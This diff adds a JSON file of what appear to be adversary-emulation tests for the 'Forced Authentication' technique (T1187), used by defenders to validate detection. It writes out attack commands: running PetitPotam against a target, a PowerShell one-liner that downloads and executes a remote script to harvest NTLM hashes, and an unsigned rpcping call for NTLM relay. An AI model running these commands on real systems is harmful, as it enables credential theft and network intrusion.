@@ -1,0 +1,25 @@
+{
+  "ID": "T1187",
+  "Title": "Forced Authentication",
+  "Description": "Adversaries coerce or relay authentication from a remote system, capturing or leveraging credentials/hashes for use in further attacks such as NTLM relay.",
+  "atomic_tests": [
+    {
+      "title": "PetitPotam",
+      "auto_generated_guid": "485ce873-2e65-4706-9c7e-ae3ab9e14213",
+      "description": "Runs the PetitPotam executable to coerce a remote target server into authenticating to an attacker-controlled capture server via the EFS API.",
+      "command": "& \"#{petitpotam_path}\" #{captureServerIP} #{targetServerIP} #{efsApi}\nWrite-Host \"End of PetitPotam attack\"\n"
+    },
+    {
+      "title": "WinPwn - PowerSharpPack - Retrieving NTLM Hashes without Touching LSASS",
+      "auto_generated_guid": "7f06b25c-799e-40f1-89db-999c9cc84317",
+      "description": "Downloads and executes the Invoke-Internalmonologue PowerShell script to retrieve NTLM hashes without directly touching LSASS.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Internalmonologue.ps1')\nInvoke-Internalmonologue -command \"-Downgrade true -impersonate true -restore true\""
+    },
+    {
+      "title": "Trigger an authenticated RPC call to a target server with no Sign flag set",
+      "auto_generated_guid": "81cfdd7f-1f41-4cc5-9845-bb5149438e37",
+      "description": "Uses rpcping to trigger an authenticated RPC call to a target server without the Sign flag set, enabling potential relay of the authentication.",
+      "command": "rpcping -s #{server_ip} -e #{custom_port} /a connect /u NTLM 1>$Null"
+    }
+  ]
+}
